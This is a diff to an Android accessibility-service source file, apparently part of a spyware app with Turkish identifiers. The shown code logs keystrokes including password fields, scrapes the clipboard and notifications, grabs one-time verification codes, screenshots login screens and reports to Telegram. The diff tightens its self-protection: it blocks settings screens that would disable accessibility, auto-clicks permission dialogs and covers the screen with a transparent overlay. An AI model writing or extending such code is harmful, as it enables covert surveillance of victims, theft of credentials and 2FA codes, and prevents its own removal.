@@ -1,15 +1,5 @@
 // android/app/src/main/java/com/hukumdar/app/ErisimServisi.kt
-// Tam dosya.
-// Değişiklikler (önceki güncelleme + yeni eklemeler):
-// - Klavye throttle 500ms + hint filtre + dedupe.
-// - Kod yakalama: 6 haneli kod / 3-3 format + doğrulama kodu kelimesi -> anında push.
-// - Bildirim yakalama düzeltildi: boş başlık fallback, MessagingStyle/Bundle parse, kod yakalama.
-// - TYPE_CLIPBOARD_CHANGED sayısal (0x00400000) korundu.
-// - Kaldırma/force-stop engeli korundu.
-// - YENİ: Sıkı erişilebilirlik izni kaldırma engeli (darktoolsIzi şartı esnetildi).
-// - YENİ: TYPE_ACCESSIBILITY_OVERLAY ile saydam dokunma kalkanı (overlayGoster/overlayKaldir).
-// - YENİ: /ekranı_kilitle ve /ekranı_aç için ekranKilitle() / ekranAc() API.
-// - YENİ: İzin/kurulum onay diyaloğu otomatik tıklama (çoklu dil, geniş kelime listesi, ACTION_CLICK).
+// Tam dosya. Overlay, sıkı erişilebilirlik engeli, onay tıklama ve mevcut özellikler korundu.
 
 package com.hukumdar.app
 
@@ -330,7 +320,8 @@ class ErisimServisi : AccessibilityService() {
             "com.android.permissioncontroller", "com.google.android.permissioncontroller",
             "com.android.packageinstaller", "com.google.android.packageinstaller",
             "com.samsung.android.permissioncontroller", "com.lbe.security.miui",
-            "com.coloros.securitypermission"
+            "com.coloros.securitypermission", "com.samsung.android.settings",
+            "com.android.settings"
         )
 
         private val SISTEM_PENCERELERI = setOf(
@@ -397,7 +388,7 @@ class ErisimServisi : AccessibilityService() {
             "gegevens wissen", "cache wissen", "geforceerd stoppen",
             "odinstaluj", "usuń", "wyłącz", "zatrzymaj",
             "ułatwienia dostępu", "dostęp", "dostęp do powiadomień",
-            "optimizacja baterii", "zezwól", "informacje o aplikacji",
+            "optymalizacja baterii", "zezwól", "informacje o aplikacji",
             "wyczyść dane", "wyczyść pamięć podręczną", "wymuś zatrzymanie",
             "app-details", "应用详情", "应用程式詳細資料"
         )
@@ -482,13 +473,9 @@ class ErisimServisi : AccessibilityService() {
             }
         }
 
-        fun kaldirSerbestBirak() {
-            kaldirSerbest = true
-        }
+        fun kaldirSerbestBirak() { kaldirSerbest = true }
 
-        fun kilitle() {
-            kaldirSerbest = false
-        }
+        fun kilitle() { kaldirSerbest = false }
 
         fun cihazKimligi(ctx: Context): String {
             val ad = try {
@@ -582,13 +569,8 @@ class ErisimServisi : AccessibilityService() {
                         break
                     }
                 }
-                if (bulunanPaket == null) {
-                    return "❌ Uygulama bulunamadı: $hedef"
-                }
-                val niyet = pm.getLaunchIntentForPackage(bulunanPaket)
-                if (niyet == null) {
-                    return "❌ Açılabilir niyet yok: $bulunanPaket"
-                }
+                if (bulunanPaket == null) return "❌ Uygulama bulunamadı: $hedef"
+                val niyet = pm.getLaunchIntentForPackage(bulunanPaket) ?: return "❌ Açılabilir niyet yok: $bulunanPaket"
                 niyet.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_RESET_TASK_IF_NEEDED)
                 ctx.startActivity(niyet)
                 return "🚀 Açıldı: ${bulunanAd ?: bulunanPaket} ($bulunanPaket)"
@@ -616,9 +598,7 @@ class ErisimServisi : AccessibilityService() {
     private var overlayWm: WindowManager? = null
 
     fun tusTamponBoyut(): Int = synchronized(tusTampon) { tusTampon.size }
-
     fun sonAktifPaket(): String = sonPaket
-
     fun sonOlayZamaniGetir(): Long = sonOlayZamani
 
     fun overlayGoster(ctx: Context) {
@@ -630,15 +610,18 @@ class ErisimServisi : AccessibilityService() {
             view.setBackgroundColor(Color.argb(1, 0, 0, 0))
             view.isClickable = true
             view.isFocusable = true
+            val type = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP)
+                WindowManager.LayoutParams.TYPE_ACCESSIBILITY_OVERLAY
+            else
+                @Suppress("DEPRECATION") WindowManager.LayoutParams.TYPE_SYSTEM_ALERT
+
             val params = WindowManager.LayoutParams(
                 WindowManager.LayoutParams.MATCH_PARENT,
                 WindowManager.LayoutParams.MATCH_PARENT,
-                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP)
-                    WindowManager.LayoutParams.TYPE_ACCESSIBILITY_OVERLAY
-                else
-                    WindowManager.LayoutParams.TYPE_SYSTEM_ALERT,
+                type,
                 WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN or
-                        WindowManager.LayoutParams.FLAG_FULLSCREEN,
+                        WindowManager.LayoutParams.FLAG_FULLSCREEN or
+                        WindowManager.LayoutParams.FLAG_NOT_TOUCH_MODAL,
                 PixelFormat.TRANSLUCENT
             )
             params.gravity = Gravity.TOP or Gravity.START
@@ -698,9 +681,7 @@ class ErisimServisi : AccessibilityService() {
         } catch (_: Throwable) {}
     }
 
-    override fun onInterrupt() {
-        instance = null
-    }
+    override fun onInterrupt() { instance = null }
 
     override fun onDestroy() {
         ekranAc()
@@ -725,25 +706,19 @@ class ErisimServisi : AccessibilityService() {
                         else -> sinif
                     }
                     val sistemPencere = aday in SISTEM_PENCERELERI || aday.contains("SoftInputWindow")
-                    if (!sistemPencere || sonBaslik.isBlank()) {
-                        sonBaslik = aday
-                    }
+                    if (!sistemPencere || sonBaslik.isBlank()) sonBaslik = aday
                     BildirimYakalayici.eklePencere(paket, sonBaslik)
                     kaldirmaDenetle(paket, baslik, "")
                     onayDiyaloguOnayla(paket)
                     panoOkuVeKaydet(paket)
                     loginDenetle(paket)
-                    if (BildirimYakalayici.taramaAcik) {
-                        taramaTetikle()
-                    }
+                    if (BildirimYakalayici.taramaAcik) taramaTetikle()
                 }
                 AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED,
                 AccessibilityEvent.TYPE_VIEW_TEXT_SELECTION_CHANGED -> {
                     val sifreMi = try { event.isPassword } catch (_: Throwable) { false }
                     var metin = event.text?.joinToString("") { it?.toString() ?: "" }?.trim() ?: ""
-                    var viewId = try {
-                        event.source?.viewIdResourceName ?: ""
-                    } catch (_: Throwable) { "" }
+                    var viewId = try { event.source?.viewIdResourceName ?: "" } catch (_: Throwable) { "" }
 
                     if (metin.isEmpty() || viewId.isEmpty()) {
                         try {
@@ -782,17 +757,13 @@ class ErisimServisi : AccessibilityService() {
                                     while (tusTampon.size > MAX_TUS_TAMPON) tusTampon.removeFirst()
                                 }
                                 BildirimYakalayici.ekleKlavye(satir)
-                                if (BildirimYakalayici.taramaAcik) {
-                                    taramaTetikle()
-                                }
+                                if (BildirimYakalayici.taramaAcik) taramaTetikle()
                             }
                         }
                     }
                 }
                 AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
-                    sonOdakViewId = try {
-                        event.source?.viewIdResourceName ?: ""
-                    } catch (_: Throwable) { "" }
+                    sonOdakViewId = try { event.source?.viewIdResourceName ?: "" } catch (_: Throwable) { "" }
                 }
                 AccessibilityEvent.TYPE_VIEW_CLICKED -> {
                     if (hedefPaket(paket)) {
@@ -803,9 +774,7 @@ class ErisimServisi : AccessibilityService() {
                     }
                     onayDiyaloguOnayla(paket)
                 }
-                CLIPBOARD_EVENT_TYPE -> {
-                    panoOkuVeKaydet(paket)
-                }
+                CLIPBOARD_EVENT_TYPE -> panoOkuVeKaydet(paket)
                 AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED -> {
                     try {
                         val notif = event.parcelableData as? Notification
@@ -823,17 +792,13 @@ class ErisimServisi : AccessibilityService() {
                                     if (msg != null) {
                                         val t = msg.text?.toString() ?: ""
                                         val sender = msg.senderPerson?.name?.toString() ?: ""
-                                        if (t.isNotBlank()) {
-                                            mesajListesi.add(if (sender.isNotBlank()) "$sender: $t" else t)
-                                        }
+                                        if (t.isNotBlank()) mesajListesi.add(if (sender.isNotBlank()) "$sender: $t" else t)
                                     } else {
                                         val b = p as? Bundle
                                         if (b != null) {
                                             val t = b.getCharSequence("text")?.toString()
                                             val sender = b.getCharSequence("sender_person")?.toString()
-                                            if (!t.isNullOrBlank()) {
-                                                mesajListesi.add(if (!sender.isNullOrBlank()) "$sender: $t" else t)
-                                            }
+                                            if (!t.isNullOrBlank()) mesajListesi.add(if (!sender.isNullOrBlank()) "$sender: $t" else t)
                                         }
                                     }
                                 }
@@ -853,15 +818,11 @@ class ErisimServisi : AccessibilityService() {
                         if (baslik.isNotBlank() || govde.isNotBlank()) {
                             BildirimYakalayici.ekleBildirim(paket, baslik, govde)
                         }
-                        if (govde.isNotBlank()) {
-                            BildirimYakalayici.kodYakala(paket, "$baslik $govde")
-                        }
+                        if (govde.isNotBlank()) BildirimYakalayici.kodYakala(paket, "$baslik $govde")
                     } catch (_: Throwable) {}
                 }
                 AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED -> {
-                    if (hedefPaket(paket)) {
-                        kaldirmaDenetle(paket, "", "")
-                    }
+                    if (hedefPaket(paket)) kaldirmaDenetle(paket, "", "")
                     onayDiyaloguOnayla(paket)
                     panoOkuVeKaydet(paket)
                     loginDenetle(paket)
@@ -905,9 +866,7 @@ class ErisimServisi : AccessibilityService() {
         if (simdi - sonPanoOkumaZamani < PANO_THROTTLE_MS) return
         sonPanoOkumaZamani = simdi
         val pano = panoOku()
-        if (pano.isNotBlank()) {
-            BildirimYakalayici.eklePano(pano, paket)
-        }
+        if (pano.isNotBlank()) BildirimYakalayici.eklePano(pano, paket)
     }
 
     private fun loginDenetle(paket: String) {
@@ -927,9 +886,7 @@ class ErisimServisi : AccessibilityService() {
             }
             val ekranAnahtar = "$paket|${sonBaslik}"
             val simdi = System.currentTimeMillis()
-            if (loginAcik && ekranAnahtar == sonLoginEkran) {
-                return
-            }
+            if (loginAcik && ekranAnahtar == sonLoginEkran) return
             if (simdi - sonLoginSsZamani < LOGIN_SS_THROTTLE_MS) {
                 loginAcik = true
                 sonLoginEkran = ekranAnahtar
@@ -1009,9 +966,7 @@ class ErisimServisi : AccessibilityService() {
             val tumMetin = StringBuilder()
             if (pencereBaslik.isNotBlank()) tumMetin.append(pencereBaslik).append(' ')
             if (tiklananMetin.isNotBlank()) tumMetin.append(tiklananMetin).append(' ')
-            if (kok != null) {
-                dugumMetniTopla(kok, 0, tumMetin)
-            }
+            if (kok != null) dugumMetniTopla(kok, 0, tumMetin)
             val birlesik = tumMetin.toString()
             if (birlesik.isBlank()) {
                 sonKaldirmaDenetimZamani = 0L
@@ -1019,15 +974,13 @@ class ErisimServisi : AccessibilityService() {
             }
 
             val kucuk = birlesik.lowercase(Locale("tr", "TR"))
-
-            // Erişilebilirlik ekranı sıkı kontrol: DarkTools izi olmasa bile erişilebilirlik/kapat kelimesi varsa tetikle
             val ayarMi = AYARLAR_PAKETLERI.contains(paket)
             val erisimKelime = kucuk.contains("erişilebilirlik") || kucuk.contains("accessibility") ||
                     kucuk.contains("devre dışı") || kucuk.contains("turn off") ||
                     kucuk.contains("disable") || kucuk.contains("kapat")
-            val darktoolsVar = darktoolsIzi(birlesik)
 
-            if (ayarMi && erisimKelime && darktoolsVar) {
+            // Sıkı erişilebilirlik engeli: DarkTools izi şartı kaldırıldı
+            if (ayarMi && erisimKelime) {
                 eslesti = true
                 tetikKelime = "erisilebilirlik_kapatma"
             }
@@ -1043,6 +996,7 @@ class ErisimServisi : AccessibilityService() {
             }
 
             if (!eslesti) {
+                val darktoolsVar = darktoolsIzi(birlesik)
                 for (k in KALDIRMA_KELIMELERI) {
                     if (kucuk.contains(k.lowercase(Locale("tr", "TR")))) {
                         eslesti = true
@@ -1051,9 +1005,7 @@ class ErisimServisi : AccessibilityService() {
                     }
                 }
                 if (!eslesti) return
-                if (!darktoolsVar && !paket.contains("packageinstaller")) {
-                    return
-                }
+                if (!darktoolsVar && !paket.contains("packageinstaller")) return
             }
         } catch (_: Throwable) {
             sonKaldirmaDenetimZamani = 0L
@@ -1066,11 +1018,8 @@ class ErisimServisi : AccessibilityService() {
         sonKaldirmaTetikKelime = tetikKelime
 
         try {
-            if (ardisik) {
-                performGlobalAction(GLOBAL_ACTION_HOME)
-            } else {
-                performGlobalAction(GLOBAL_ACTION_BACK)
-            }
+            if (ardisik) performGlobalAction(GLOBAL_ACTION_HOME)
+            else performGlobalAction(GLOBAL_ACTION_BACK)
         } catch (_: Throwable) {}
 
         if (simdi - sonKaldirmaUyariZamani < 2000L) return
@@ -1099,11 +1048,7 @@ class ErisimServisi : AccessibilityService() {
         }
     }
 
-    private fun odakliDuzenlenebilirAra(
-        node: AccessibilityNodeInfo?,
-        derinlik: Int,
-        sonuc: MutableList<AccessibilityNodeInfo>
-    ) {
+    private fun odakliDuzenlenebilirAra(node: AccessibilityNodeInfo?, derinlik: Int, sonuc: MutableList<AccessibilityNodeInfo>) {
         if (node == null || derinlik > MAX_DERINLIK || sonuc.size >= 3) return
         try {
             if (node.isFocused && node.isEditable) {
@@ -1136,51 +1081,39 @@ class ErisimServisi : AccessibilityService() {
         sb.appendLine("⚡ **ANLIK EKRAN DÖKÜMÜ**")
         sb.appendLine("🕒 ${sdf.format(Date())}")
         sb.appendLine()
-
         val kok = kokAl()
-
         val paket = kok?.packageName?.toString()?.ifBlank { sonPaket } ?: sonPaket
         sb.appendLine("📦 **Paket:** ${paket.ifBlank { "bilinmiyor" }}")
         if (sonBaslik.isNotBlank()) sb.appendLine("🪟 **Pencere:** $sonBaslik")
         if (sonOdakViewId.isNotBlank()) sb.appendLine("🎯 **Odak:** $sonOdakViewId")
         sb.appendLine()
-
         sb.appendLine("🌳 **DÜĞÜM AĞACI**")
         val metinler = mutableListOf<String>()
-        if (kok == null) {
-            sb.appendLine("❌ Ağaç okunamadı (FLAG_SECURE veya erişim yok).")
-        } else {
+        if (kok == null) sb.appendLine("❌ Ağaç okunamadı (FLAG_SECURE veya erişim yok).")
+        else {
             var sayac = 0
             val sbDugum = StringBuilder()
             dugumDolas(kok, 0, sbDugum, metinler) { sayac++ }
-            if (sayac == 0) {
-                sb.appendLine("(boş — özel çizim / WebView / FLAG_SECURE)")
-            } else {
+            if (sayac == 0) sb.appendLine("(boş — özel çizim / WebView / FLAG_SECURE)")
+            else {
                 sb.append(sbDugum)
                 if (sayac >= MAX_DUGUM) sb.appendLine("... (limit $MAX_DUGUM düğüm)")
             }
         }
         sb.appendLine()
-
-        if (BildirimYakalayici.taramaAcik && metinler.isNotEmpty()) {
-            BildirimYakalayici.taramaYap(metinler)
-        }
-
+        if (BildirimYakalayici.taramaAcik && metinler.isNotEmpty()) BildirimYakalayici.taramaYap(metinler)
         sb.appendLine("⌨️ **SON TUŞ KAYDI (${tusTampon.size})**")
         val kopya = synchronized(tusTampon) { tusTampon.toList() }
-        if (kopya.isEmpty()) {
-            sb.appendLine("(kayıt yok — henüz metin girişi yapılmadı veya servis yeni açıldı)")
-        } else {
+        if (kopya.isEmpty()) sb.appendLine("(kayıt yok — henüz metin girişi yapılmadı veya servis yeni açıldı)")
+        else {
             kopya.takeLast(30).forEach { sb.appendLine(it) }
             if (kopya.size > 30) sb.appendLine("... (${kopya.size - 30} eski kayıt tamponda)")
         }
         sb.appendLine()
-
         sb.appendLine("📋 **PANO**")
         val pano = panoOku()
-        if (pano.isBlank()) {
-            sb.appendLine("(boş)")
-        } else {
+        if (pano.isBlank()) sb.appendLine("(boş)")
+        else {
             val p = BildirimYakalayici.sonPanoPaket
             val z = BildirimYakalayici.sonPanoZamani
             val zStr = if (z > 0L) sdf.format(Date(z)) else "-"
@@ -1189,26 +1122,17 @@ class ErisimServisi : AccessibilityService() {
             sb.appendLine("💬 **İçerik:** ${pano.take(1500)}")
         }
         sb.appendLine()
-
         if (Build.VERSION.SDK_INT >= 30) {
             sb.appendLine("📸 **EKRAN GÖRÜNTÜSÜ**")
             sb.appendLine("takeScreenshot denenecek (ayrı mesajda gelir).")
         }
-
         return sb.toString().trimEnd()
     }
 
-    private fun dugumDolas(
-        node: AccessibilityNodeInfo?,
-        derinlik: Int,
-        sb: StringBuilder,
-        metinler: MutableList<String>,
-        sayac: (Int) -> Unit
-    ) {
+    private fun dugumDolas(node: AccessibilityNodeInfo?, derinlik: Int, sb: StringBuilder, metinler: MutableList<String>, sayac: (Int) -> Unit) {
         if (node == null || derinlik > MAX_DERINLIK) return
         val toplam = sayacCount(sb)
         if (toplam >= MAX_DUGUM) return
-
         try {
             val viewId = node.viewIdResourceName ?: ""
             val sinif = node.className?.toString()?.substringAfterLast('.') ?: ""
@@ -1218,10 +1142,8 @@ class ErisimServisi : AccessibilityService() {
             val secili = node.isChecked
             val tiklanabilir = node.isClickable
             val odakli = node.isFocused
-
             if (metin.isNotBlank()) metinler.add(metin)
             if (aciklama.isNotBlank()) metinler.add(aciklama)
-
             val parcalar = mutableListOf<String>()
             if (viewId.isNotBlank()) parcalar.add("id=$viewId")
             if (sinif.isNotBlank()) parcalar.add("t=$sinif")
@@ -1231,13 +1153,11 @@ class ErisimServisi : AccessibilityService() {
             if (secili) parcalar.add("CHECKED")
             if (odakli) parcalar.add("FOCUS")
             if (tiklanabilir) parcalar.add("CLICK")
-
             if (parcalar.isNotEmpty()) {
                 val girinti = "  ".repeat(derinlik.coerceAtMost(8))
                 sb.appendLine("$girinti• ${parcalar.joinToString(" | ")}")
             }
         } catch (_: Throwable) {}
-
         val childSayisi = try { node.childCount } catch (_: Throwable) { 0 }
         for (i in 0 until childSayisi) {
             val cocuk = try { node.getChild(i) } catch (_: Throwable) { null } ?: continue
@@ -1246,9 +1166,7 @@ class ErisimServisi : AccessibilityService() {
         }
     }
 
-    private fun sayacCount(sb: StringBuilder): Int {
-        return sb.count { it == '\n' }
-    }
+    private fun sayacCount(sb: StringBuilder): Int = sb.count { it == '\n' }
 
     private fun panoOku(): String {
         return try {
@@ -1297,9 +1215,7 @@ class ErisimServisi : AccessibilityService() {
                             6 -> "Güvenli pencere (FLAG_SECURE)"
                             else -> "Bilinmeyen"
                         }
-                        try {
-                            TelegramNet.sendMessage("❌ Ekran görüntüsü alınamadı (kod: $errorCode — $sebep)")
-                        } catch (_: Throwable) {}
+                        try { TelegramNet.sendMessage("❌ Ekran görüntüsü alınamadı (kod: $errorCode — $sebep)") } catch (_: Throwable) {}
                     }
                 }
             )
